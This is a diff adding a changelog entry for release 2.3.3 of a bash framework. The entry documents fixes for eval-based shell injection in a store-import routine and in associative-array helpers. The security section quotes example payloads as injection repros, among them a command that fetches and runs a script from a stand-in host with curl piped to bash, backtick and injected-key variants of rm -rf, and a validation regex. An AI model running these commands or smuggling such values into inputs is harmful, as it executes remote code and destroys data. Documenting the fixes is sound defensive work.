@@ -6,6 +6,26 @@ Versioning follows [Semantic Versioning](https://semver.org/).
 
 ---
 
+## [2.3.3] — 2026-12-11
+
+### Security
+- **CRITICAL: `ab::store::import FILE [STORE]` executed file content as shell code.** The import loop ran `eval "ab::store::set \"${key}\" ${value} …"` over every line of an untrusted file, so lines like `TOKEN=$(curl evil.example/payload.sh | bash)` or ``LEGACY=`rm -rf /data` `` executed their embedded command substitutions/backticks, and a hostile key (`INJ_KEY"; rm -rf …`) escaped the quoting entirely. The loop is now eval-free: parameter-expansion parsing, one matching quote pair stripped from values, optional `export ` prefix handled, everything stored **literally**. Regression-tested in `tests/modules/test_store.sh` ("Import (no-eval)" section asserts the malicious payloads never execute and are stored verbatim).
+- **HIGH: `runtime/compat.sh` re-parsed every associative-array key as shell syntax** (`eval "${arr}[${key}]=…"`) — the shared primitive behind registry, store, mutex, template and task state. Any key containing `"`, `$(`, backticks, `;`, `]` or spaces either threw syntax errors or executed injected code (discovered by the new store-import security test). All five assoc operations (`get/set/has/unset/keys`, plus `count`) now use **namerefs** on bash — keys and values are never re-parsed. A memoized `ab::compat::_is_assoc` check keeps the hot path fork-free (one `declare -p` per distinct array name per process, then cached). The zsh branches intentionally remain eval-based (zsh is unavailable in this environment — migrating them is tracked in `docs/security/audit-log.md`).
+
+### Fixed
+- **`generated/index.sh` embedded absolute build-machine paths** (46 entries like `/home/<user>/AstraBash/modules/git`) — meaningless on any other clone and a portability break for the tracked build artifact. `ab build` now emits repo-relative paths (`modules/git`). Regression test added: `tests/integration/test_build_artifacts.sh` (new test file, 10 assertions: assets exist/non-empty, zero absolute paths in inventory lines, ≥40 modules listed, autoload.map well-formed with 997 entries, spot-checked mappings).
+- **`ab::template` context restore — hostile snapshot keys hardened**: keys are validated (`^[A-Za-z_][A-Za-z0-9_.-]*$`) before being interpolated into the decode eval; invalid keys are skipped with a `[template] WARN` instead of breaking the eval string. Values remain `%q`-quoted (safe decode by design).
+
+### Added
+- **Security audit log**: `docs/security/audit-log.md` — the first systematic eval audit (every `eval` in `runtime/`, `modules/`, `bin/ab` inventoried and classified FIXED / VALIDATED / BY DESIGN, with the injection repros, the fix description and four concrete follow-up recommendations including a zsh CI job and nameref migration for the remaining call-by-name sites).
+- **Resolver alias API tests**: `tests/runtime/test_resolver.sh` gains an 11-assertion section covering the previously untested documented aliases — `ab::resolver::get_deps` (required + optional deps listed; unknown module → rc 1; missing id → rc 2), `ab::resolver::resolve_dep_order` (deps precede dependant; output identical to `resolve_list`), `ab::resolver::has_cycle` (clean → rc 1, cycle → rc 0, breaks cleanly after cleanup) — using a synthetic `qa_dep_*` dependency chain registered in-process (no shipped module declares deps today, so a fixture was required for meaningful assertions).
+
+### Verified
+- Full test suite: **66/66 test files green** (65 + the new `test_build_artifacts.sh`).
+- Flakiness check: `runtime/test_lock.sh`, `runtime/test_kernel.sh`, `integration/test_stress.sh` × 5 consecutive runs each — all green, stable durations (no flapping).
+
+---
+
 ## [2.3.2] — 2026-12-11
 
 ### Fixed
